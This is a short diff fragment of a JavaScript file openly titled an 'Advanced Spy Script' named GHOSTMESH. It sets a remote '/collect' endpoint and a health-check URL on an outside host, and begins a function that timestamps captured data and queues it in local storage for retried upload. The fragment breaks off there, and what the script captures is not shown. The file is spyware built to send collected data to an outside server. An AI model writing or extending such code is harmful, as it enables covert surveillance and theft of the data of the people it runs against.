@@ -1,10 +1,8 @@
 // ============================================================
 // 💀 GHOSTMESH — Advanced Spy Script (Queue + Retry)
 // ============================================================
-
 const SERVER_URL = "https://ghostcapture-1.onrender.com/collect";
 const HEALTH_URL = "https://ghostcapture-1.onrender.com/health";
-
 // ---- ۱. ذخیره در صف (Local Storage) ----
 function saveToQueue(data) {
     data.timestamp = new Date().toISOString();
